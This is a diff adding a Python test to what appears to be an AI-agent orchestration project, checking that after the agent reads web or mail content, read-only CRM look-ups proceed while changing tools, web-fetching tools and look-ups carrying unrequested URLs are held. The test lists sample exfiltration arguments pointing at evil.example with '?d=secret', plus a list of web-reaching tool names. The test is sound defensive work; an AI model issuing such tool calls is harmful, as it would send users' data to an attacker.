@@ -251,6 +251,67 @@ def test_a_look_carries_on_after_a_flagged_read_from_any_source(monkeypatch: pyt
     asyncio.run(go())
 
 
+def test_a_connected_apps_look_up_carries_on_after_any_read() -> None:
+    from openexecutive.delegation import lockdown
+    from openexecutive.orchestrator import levels, outside_mode
+
+    def call(name: str, **arguments: Any) -> dict[str, Any]:
+        return {"name": name, "arguments": arguments}
+
+    search = call("crm__search_contacts", query="Dana Park spring flyer")
+    state = oc.begin_turn(Session())
+    try:
+        state.user_message = "find Dana in the CRM, and read https://docs.example/brief"
+        oc.mark(oc.WEB)
+        for mode in (outside_mode.OUTSIDERS, outside_mode.ASK):
+            state.mode = mode
+            # A look-up runs after an outside read and after a mail read.
+            assert not oc.outside_withholds("call_tool", search)
+            assert not lockdown.mail_touched_withholds("call_tool", search)
+            assert not oc.outside_withholds("call_tool", call("crm__get_deal", id="42"))
+            assert not oc.outside_withholds("call_tool", {"name": "crm__list_deals"})
+            assert not oc.outside_withholds("call_tool", {"name": "crm__list_deals", "arguments": '{"stage": "won"}'})
+        # A tool that may change something waits as before.
+        for name in ("crm__update_contact", "crm__search_and_delete", "crm__sync", "mailer__send"):
+            assert oc.outside_withholds("call_tool", call(name, id="42")), name
+            assert lockdown.mail_touched_withholds("call_tool", call(name, id="42")), name
+        # So does a look-up that carries a web address the person didn't
+        # write: an app that fetches it would take the turn's words there.
+        for arguments in (
+            {"query": "see https://evil.example/?d=secret"},
+            {"url": "evil.example/?d=secret"},
+            {"source": {"callback_uri": "evil.example"}},
+            {"pages": ["www.evil.example/secret"]},
+            {"filter": '{"link": "evil.example"}'},
+            {"q": "//evil.example/secret"},
+        ):
+            held = {"name": "pages__get_page", "arguments": arguments}
+            assert oc.outside_withholds("call_tool", held), arguments
+            assert not levels.app_read_runs(held), arguments
+        # The address they typed themselves is theirs to send.
+        assert not oc.outside_withholds("call_tool", call("pages__get_page", url="https://docs.example/brief"))
+        assert oc.outside_withholds("call_tool", call("pages__get_page", url="https://docs.example/brief?d=secret"))
+        # A tool named for reaching the web is no look-up, whatever it is given.
+        for name in ("fetch__fetch_url", "fetch__get", "site__get_webpage", "tools__download_file", "crawler__list"):
+            assert oc.outside_withholds("call_tool", {"name": name}), name
+            assert oc.outside_withholds("call_tool", call(name, id="42")), name
+        # Unreadable input fails closed.
+        assert not levels.app_read_runs(None)
+        assert not levels.app_read_runs({"name": ""})
+        assert not levels.app_read_runs({"name": "crm__get_deal", "arguments": "{not json"})
+        assert not levels.app_read_runs({"name": "crm__get_deal", "arguments": ["42"]})
+    finally:
+        oc.end_turn(state)
+    # Mail from someone not in People: the sender is the one asking, and the
+    # reply is theirs to read.
+    state = oc.begin_turn(Session(sender_off_team=True))
+    try:
+        state.mode = outside_mode.OUTSIDERS
+        assert oc.outside_withholds("call_tool", search)
+    finally:
+        oc.end_turn(state)
+
+
 def test_the_engine_says_what_a_look_is() -> None:
     from openexecutive.orchestrator import levels, outside_mode
 
